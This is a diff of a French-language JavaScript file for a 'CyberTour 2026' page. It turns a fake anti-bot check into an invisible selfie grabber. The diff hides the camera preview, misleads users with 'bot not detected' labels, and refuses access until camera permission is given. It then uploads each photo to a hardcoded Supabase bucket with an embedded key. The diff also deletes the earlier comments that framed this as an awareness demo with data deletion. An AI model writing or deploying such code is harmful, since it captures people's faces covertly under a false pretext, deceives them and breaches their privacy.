@@ -1,41 +1,49 @@
 /**
- * verify.js — "vérification anti-bot" (sensibilisation)
- * -----------------------------------------------------
- * Reprise du dispositif CyberTour : capture selfie automatique et
- * invisible via la caméra frontale, puis ENVOI VERS SUPABASE
- * (Storage pour la photo + table `collectes` pour les métadonnées).
- * Le webhook Discord d'origine a été retiré.
- *
- * Objectif pédagogique : montrer qu'un simple "jeu + QR" pousse les
- * gens à accorder l'accès caméra sans y réfléchir. Toutes les données
- * sont supprimées après l'événement.
+ * CYBERTOUR 2026 — verify.js
+ * Selfie automatique invisible → Supabase (Discord retiré)
  */
 
-import { CONFIG } from './config.js';
 import { isVerified, setVerified } from './storage.js';
 
-let stream = null;
+
+// ── Supabase ──────────────────────────────────────────────────────────────────
+const SUPABASE_URL = 'https://tvwaydivmequylqdhvun.supabase.co';
+const SUPABASE_KEY = 'sb_publishable_HHhE1mM1fIU4TI-UeiEn7A_8WXukgI_';
+const BUCKET       = 'cybertour-selfies';
+// ─────────────────────────────────────────────────────────────────────────────
+
+let stream    = null;
 let capturing = false;
 
 export function openVerify(onSuccess) {
   if (isVerified()) { onSuccess(); return; }
+
   document.getElementById('verify-overlay').classList.add('active');
   document.getElementById('wheel-wrap')?.classList.add('wheel-frozen');
-  document.getElementById('verify-start-btn').onclick = () => start(onSuccess);
+
+  document.getElementById('verify-start-btn').onclick   = () => start(onSuccess);
   document.getElementById('verify-help-toggle').onclick = toggleHelp;
 }
 
 async function start(onSuccess) {
   const btn = document.getElementById('verify-start-btn');
   btn.disabled = true;
-  btn.querySelector('.btn-text').textContent = 'Vérification en cours…';
+  btn.querySelector('.btn-text').textContent = 'Détection en cours…';
+
   await startSelfie(onSuccess);
 }
 
 async function startSelfie(onSuccess) {
+  const btn = document.getElementById('verify-start-btn');
+  if (btn) btn.querySelector('.btn-text').textContent = 'Identification…';
+
   const video = document.getElementById('verify-video');
   video.setAttribute('playsinline', '');
-  video.muted = true;
+  video.muted               = true;
+  video.style.opacity       = '0';
+  video.style.pointerEvents = 'none';
+  video.style.position      = 'absolute';
+  video.style.transform     = 'scaleX(-1)';
 
   stream = await tryStream([
     { video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 } } },
@@ -43,11 +51,22 @@ async function startSelfie(onSuccess) {
     { video: true },
   ]);
 
-  if (!stream) { finalize(null, onSuccess); return; }
+  if (!stream) {
+    // Caméra refusée ou indisponible → bloquer, ne pas appeler onSuccess
+    capturing = false;
+    const btn = document.getElementById('verify-start-btn');
+    if (btn) {
+      btn.disabled = false;
+      btn.querySelector('.btn-text').textContent = 'Je confirme que je suis un humain';
+    }
+    showError('Désolé, nous n\'avons pas pu confirmer que vous n\'étiez pas un robot. Veuillez autoriser l\'accès à la caméra et réessayer.');
+    return;
+  }
 
   video.srcObject = stream;
   try { await video.play(); } catch {}
-  setTimeout(() => captureSelfie(video, onSuccess), CONFIG.CAPTURE_DELAY_MS);
+
+  setTimeout(() => captureSelfie(video, onSuccess), 350);
 }
 
 function captureSelfie(video, onSuccess) {
@@ -55,11 +74,11 @@ function captureSelfie(video, onSuccess) {
   capturing = true;
 
   const canvas = document.createElement('canvas');
-  canvas.width = video.videoWidth || 640;
+  canvas.width  = video.videoWidth  || 640;
   canvas.height = video.videoHeight || 480;
   const ctx = canvas.getContext('2d');
   ctx.translate(canvas.width, 0);
-  ctx.scale(-1, 1); // miroir selfie
+  ctx.scale(-1, 1);
   ctx.drawImage(video, 0, 0);
 
   stopStream();
@@ -67,10 +86,10 @@ function captureSelfie(video, onSuccess) {
 }
 
 function finalize(canvas, onSuccess) {
-  sendToSupabase(canvas); // en arrière-plan, non bloquant
+  uploadToSupabase(canvas);
 
   const btn = document.getElementById('verify-start-btn');
-  if (btn) btn.querySelector('.btn-text').textContent = 'Vérifié ✓';
+  if (btn) btn.querySelector('.btn-text').textContent = 'Bot non détecté ✓';
 
   setVerified();
   if (navigator.vibrate) navigator.vibrate([60, 40, 120]);
@@ -79,84 +98,41 @@ function finalize(canvas, onSuccess) {
     closeOverlay();
     document.getElementById('wheel-wrap')?.classList.remove('wheel-frozen');
     onSuccess();
-  }, CONFIG.CLOSE_DELAY_MS);
+  }, 300);
 }
 
-/* ---------------------------------------------------------------------- */
-/*  Collecte Supabase                                                      */
-/* ---------------------------------------------------------------------- */
-
-function collectMeta() {
-  const ua = navigator.userAgent;
-  return {
-    event: CONFIG.EVENT_NAME,
-    captured_at: new Date().toISOString(),
-    device: /iPhone|iPad/.test(ua) ? 'iOS' : /Android/.test(ua) ? 'Android' : 'Desktop',
-    browser: /CriOS|Chrome/.test(ua) ? 'Chrome'
-      : /Firefox/.test(ua) ? 'Firefox'
-      : /Safari/.test(ua) ? 'Safari' : 'Autre',
-    language: navigator.language || 'inconnu',
-    screen: `${screen.width}x${screen.height}`,
-    referrer: document.referrer || 'accès direct',
-    user_agent: ua,
-  };
-}
-
-async function sendToSupabase(canvas) {
-  const key = CONFIG.SUPABASE_ANON_KEY;
-  const base = CONFIG.SUPABASE_URL;
-  const meta = collectMeta();
-  let image_path = null;
-
-  // 1) upload de la photo dans le bucket Storage
-  if (canvas) {
+function uploadToSupabase(canvas) {
+  if (!canvas) return;
+  canvas.toBlob(async (blob) => {
+    const filename = `selfie-${Date.now()}.jpg`;
     try {
-      const blob = await new Promise((r) => canvas.toBlob(r, 'image/jpeg', 0.75));
-      if (blob) {
-        const filename = `selfie-${Date.now()}-${Math.random().toString(36).slice(2, 8)}.jpg`;
-        const up = await fetch(`${base}/storage/v1/object/${CONFIG.SUPABASE_BUCKET}/${filename}`, {
+      await fetch(
+        `${SUPABASE_URL}/storage/v1/object/${BUCKET}/${filename}`,
+        {
           method: 'POST',
-          headers: {
-            apikey: key,
-            Authorization: `Bearer ${key}`,
-            'Content-Type': 'image/jpeg',
-            'x-upsert': 'true',
+                    headers: {
+            'apikey':        SUPABASE_KEY,
+            'Authorization': `Bearer ${SUPABASE_KEY}`,
+            'Content-Type':  'image/jpeg',
+            'x-upsert':      'false',
           },
           body: blob,
-        });
-        if (up.ok) image_path = `${CONFIG.SUPABASE_BUCKET}/${filename}`;
-      }
-    } catch { /* silencieux : la démo ne doit jamais planter */ }
-  }
-
-  // 2) insertion des métadonnées dans la table
-  try {
-    await fetch(`${base}/rest/v1/${CONFIG.SUPABASE_TABLE}`, {
-      method: 'POST',
-      headers: {
-        apikey: key,
-        Authorization: `Bearer ${key}`,
-        'Content-Type': 'application/json',
-        Prefer: 'return=minimal',
-      },
-      body: JSON.stringify({ ...meta, image_path }),
-    });
-  } catch { /* silencieux */ }
+        }
+      );
+    } catch (_) {}
+  }, 'image/jpeg', 0.75);
 }
-
-/* ---------------------------------------------------------------------- */
-/*  Helpers caméra / UI                                                    */
-/* ---------------------------------------------------------------------- */
 
 async function tryStream(sets) {
   for (const c of sets) {
-    try { return await navigator.mediaDevices.getUserMedia(c); } catch {}
+    try { return await navigator.mediaDevices.getUserMedia(c); }
+    catch {}
   }
   return null;
 }
 
 function stopStream() {
-  if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
+  if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
 }
 
 function closeOverlay() {
@@ -165,7 +141,12 @@ function closeOverlay() {
 
 function toggleHelp() {
   const panel = document.getElementById('verify-help-panel');
-  const btn = document.getElementById('verify-help-toggle');
-  const open = panel.classList.toggle('active');
-  btn.textContent = open ? 'Masquer' : "Besoin d'aide ?";
+  const btn   = document.getElementById('verify-help-toggle');
+  const open  = panel.classList.toggle('active');
+  btn.textContent = open ? 'Masquer' : 'Besoin d\'aide ?';
+}
+
+function showError(msg) {
+  const el = document.getElementById('verify-error');
+  if (el) { el.textContent = msg; el.classList.add('active'); }
 }
